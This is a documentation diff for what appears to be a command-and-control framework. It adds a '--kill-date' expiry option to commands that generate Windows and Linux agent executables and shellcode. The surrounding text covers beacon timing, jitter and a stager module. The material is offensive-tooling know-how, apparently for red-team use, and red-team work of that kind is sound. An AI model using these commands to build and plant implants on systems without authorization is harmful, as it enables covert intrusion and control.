@@ -281,6 +281,9 @@ generate --type windows_executable --arch amd64 --cc your.domain.com --p2p --p2p
 
 # Exact feature set instead of deriving it from the transport flags
 generate --type linux_executable --arch amd64 --cc your.domain.com --agent-tags 'with_quic with_utls'
+
+# Self-destruct deadline; omit for 60 days from build, or pass none to disable
+generate --type linux_executable --arch amd64 --cc your.domain.com --kill-date 2030-01-02
 ```
 
 Generated payloads use feature-based names instead of timestamps, so the
@@ -322,6 +325,7 @@ generate_c --type windows_gnu --arch amd64 --cc your.domain.com --format pico
 generate_c --type windows_gnu --arch amd64 --cc your.domain.com --format pico --spec /path/to/custom.spec
 # beacon cadence: awake poll window and self-reported offline grace
 generate_c --cc your.domain.com --interval 60 --jitter 50 --poll-window 5 --offline-grace 0
+generate_c --cc your.domain.com --kill-date 2030-01-02
 ```
 
 `--poll-window` is how long the agent waits for queued work after its hello
@@ -332,7 +336,10 @@ part of one jitter window, and consecutive transport failures double the wait
 deadline the agent reports for keeping its last-seen record after a disconnect;
 zero derives `interval + poll window + interval/2`. The C2 keeps the record
 until that per-agent deadline, so the operator list shows the real last-seen
-time instead of treating sleep as death. A `shellcode` artifact is marked
+time instead of treating sleep as death. `--kill-date` accepts an RFC3339
+timestamp, `YYYY-MM-DD`, Unix seconds, or `none`; omitting it gives a 60-day
+lifetime from the build, and `none` disables the deadline. A `shellcode`
+artifact is marked
 stager-run; pass it to the `stager_linux` module as `agent-pic` to embed it and
 compile out the downloader; `module_help stager_linux` lists the formats and
 embedding options.
